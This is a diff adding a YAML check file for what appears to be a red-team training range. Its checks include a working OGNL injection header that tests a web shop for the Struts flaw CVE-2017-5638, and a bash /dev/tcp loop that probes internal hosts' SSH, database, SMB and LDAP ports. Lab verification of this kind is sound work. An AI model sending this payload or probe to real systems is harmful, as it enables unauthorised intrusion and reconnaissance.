@@ -1,0 +1,24 @@
+id: range-from-outside
+kind: baseline
+title: The company as an attacker sees it
+description: >
+  Read-only checks for the Red Team Range, run on Kali: the web shop answers through the firewall,
+  it still has its known hole, and nothing else can be reached.
+fidelity: real
+check_only: true
+verify:
+  - type: command
+    name: The web shop answers through the firewall
+    command: "curl -s -m 40 -o /dev/null -w '%{http_code}' http://fw01/showcase/index.action"
+    expect_regex: '^200$'
+    timeout: 60
+  - type: command
+    name: The web shop still has CVE-2017-5638
+    command: "curl -s -m 40 -o /dev/null -D - -H \"Content-Type: %{{ '{' }}#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse'].addHeader('X-Lab',40+2)}.multipart/form-data\" http://fw01/showcase/index.action | tr -d '\\r'"
+    expect_regex: '^X-Lab: 42$'
+    timeout: 60
+  - type: command
+    name: Kali cannot reach the inside directly
+    command: "n=0; for t in 'web01 8080' 'web01 22' 'db01 3306' 'DC01 445' 'DC01 389' 'WKS01 445' 'WKS02 445'; do set -- $t; timeout 4 bash -c \"</dev/tcp/$1/$2\" 2>/dev/null && { echo \"open: $t\"; n=$((n+1)); }; done; echo \"$n of 7 open\""
+    expect_regex: '^0 of 7 open$'
+    timeout: 60
